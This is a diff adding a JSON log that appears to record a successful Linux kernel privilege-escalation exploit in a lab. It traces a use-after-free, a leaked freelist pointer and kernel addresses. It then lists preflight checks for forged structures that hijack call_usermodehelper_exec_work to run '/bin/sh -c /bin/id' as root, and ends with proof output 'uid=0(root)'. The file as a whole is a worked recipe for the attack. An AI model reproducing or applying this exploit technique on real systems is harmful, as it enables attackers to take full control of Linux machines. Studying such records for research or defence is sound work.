@@ -1,0 +1,134 @@
+{
+ "phase": {
+  "0": {
+   "clid": "4d190a6b23fd978c",
+   "carrier": "4d190a6b23fd978c0100000000000000",
+   "opensid": "4d190a6b23fd978c0200000000000000",
+   "open_st": 0
+  },
+  "1": {
+   "vsid": "4d190a6b23fd978c0300000000000000",
+   "session": "0xffff8fdf444b7800",
+   "live": 84,
+   "page": "0xffff8fdf43285000",
+   "run": 10,
+   "A": "0xffff8fdf43285240",
+   "S": "0xffff8fdf43285280",
+   "T": "0xffff8fdf432852c0"
+  },
+  "A_freed": {
+   "addr": "0xffff8fdf43285240",
+   "freep": "ecc729363b0b229c"
+  },
+  "2": {
+   "sockets": 1,
+   "x_client": "4d190a6b24fd978c",
+   "x_sid": "4d190a6b24fd978c0500000000000000",
+   "A": "0xffff8fdf43285240",
+   "xp": "0xffff8fdf76aea000",
+   "ses": "0xffff8fdf7683f780",
+   "cb": "0xffffffffc09abe10",
+   "head": "0xffff8fdf76aea1e0",
+   "next": "0xffff8fdf43285258",
+   "prev": "0xffff8fdf43285258",
+   "singleton": true,
+   "S_live": true,
+   "T_live": true
+  },
+  "freelist": {
+   "chain_ok": true,
+   "random": "0x38faca7aa8e6853",
+   "tail": [
+    "0xffff8fdf432852c0",
+    "0xffff8fdf432859c0",
+    "0xffff8fdf43285d80",
+    "0xffff8fdf43285800",
+    "0xffff8fdf43285840",
+    "0xffff8fdf43285ac0",
+    "0xffff8fdf432853c0",
+    "0xffff8fdf43285300",
+    "0xffff8fdf43285b80",
+    "0xffff8fdf43285640",
+    "0xffff8fdf43285e00",
+    "0xffff8fdf43285700",
+    "0xffff8fdf43285400",
+    "0xffff8fdf432855c0",
+    "0xffff8fdf432856c0",
+    "0xffff8fdf43285a80",
+    "0xffff8fdf43285880",
+    "0xffff8fdf43285c00",
+    "0xffff8fdf43285900",
+    "0xffff8fdf43285580",
+    "0xffff8fdf43285c80"
+   ]
+  },
+  "3": {
+   "ok": true,
+   "opens": 3,
+   "chunks": {
+    "A": {
+     "addr": "0xffff8fdf43285240",
+     "kind": "A",
+     "hex": "18f88376df8fffff18f88376df8fffff00a0ae76df8fffff"
+    },
+    "S": {
+     "addr": "0xffff8fdf43285280",
+     "kind": "S",
+     "hex": "d153c7aeffffffffc0522843df8fffffd8522843df8fffff"
+    },
+    "T": {
+     "addr": "0xffff8fdf432852c0",
+     "kind": "T",
+     "hex": "d153c7aeffffffffe0522843df8fffffe4522843df8fffff"
+    }
+   },
+   "head": {
+    "addr": "0xffff8fdf76aea1e0",
+    "next": "0xffff8fdf43285258",
+    "prev": "0xffff8fdf43285258"
+   }
+  },
+  "preflight": {
+   "head.next == A+0x18": true,
+   "head.prev == A+0x18": true,
+   "A.list.next == head": true,
+   "A.list.prev == head": true,
+   "A.callback == call_usermodehelper_exec_work": true,
+   "A.complete (u+0x20 == A+0x38) == 0": true,
+   "S.path == /bin/sh": true,
+   "S.argv == T": true,
+   "S.envp == T+0x18 (a NULL)": true,
+   "S.wait == 0": true,
+   "S.init == 0": true,
+   "S.cleanup == 0": true,
+   "T.argv[0] == /bin/sh": true,
+   "T.argv[1] == T+0x20 (\"-c\")": true,
+   "T.argv[2] == T+0x24 (cmd)": true,
+   "T.argv[3] == NULL": true,
+   "T[0x20] == \"-c\\0\"": true,
+   "T[0x24] == cmd b'/bin/id>/home/lab/PWNED.3'": true,
+   "rodata[0xffffffffaec753d1] == \"/bin/sh\\0\"": true
+  },
+  "4": {
+   "proof": "uid=0(root) gid=0(root) groups=0(root)\n",
+   "new_dmesg": [],
+   "suspicious": [],
+   "post": {
+    "0xffff8fdf43285240": "18f88376df8fffff18f88376df8fffff00a0ae76df8fffff00000000000000000000988004baffff0050000000000000020000000000000040abc643df8fffff",
+    "0xffff8fdf43285280": "04000000000000000000000000000000db04c8adffffffff00000000000000000000000000000000000000000000000000000000000000000101000000530000",
+    "0xffff8fdf432852c0": "d153c7aeffffffffe0522843df8fffffe4522843df8fffff00000000000000002d63000f2f62696e2f69643e2f686f6d652f6c61622f50574e45442e33000000"
+   },
+   "alive": 0,
+   "uid0": true
+  }
+ },
+ "findings": [],
+ "risks": [],
+ "evidence": {
+  "slide": "0x2cc00000",
+  "_text": "0xffffffffadc00000",
+  "call_usermodehelper_exec_work": "0xffffffffadc9cdc0",
+  "/bin/sh": "0xffffffffaec753d1"
+ },
+ "elapsed": 3.1
+}
